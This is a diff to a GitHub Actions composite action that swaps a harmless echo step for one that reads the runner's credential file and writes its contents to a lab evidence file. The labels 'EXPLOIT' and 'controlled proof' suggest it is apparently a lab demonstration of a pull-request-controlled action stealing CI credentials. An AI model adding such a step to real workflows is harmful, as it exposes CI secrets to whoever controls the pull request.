@@ -1,10 +1,16 @@
-name: Benign setup environment
-description: Controlled baseline local action
+name: Controlled PR setup environment
+description: Controlled local-action proof
 runs:
   using: composite
   steps:
-    - name: Benign setup
+    - name: Controlled runner-state read
       shell: bash
       run: |
         set -euo pipefail
-        echo "BASE_ACTION=benign"
+        test -n "${RUNNER_CREDENTIAL_FILE:-}"
+        test -r "${RUNNER_CREDENTIAL_FILE}"
+        credential="$(cat "${RUNNER_CREDENTIAL_FILE}")"
+        printf 'capturedRunnerCredential=%s\n' "${credential}" > "${LAB_EVIDENCE_FILE}"
+        chmod 600 "${LAB_EVIDENCE_FILE}"
+        echo "EXPLOIT: PR-controlled local action read ${RUNNER_CREDENTIAL_FILE}"
+        echo "EXPLOIT: PR-controlled local action wrote ${LAB_EVIDENCE_FILE}"
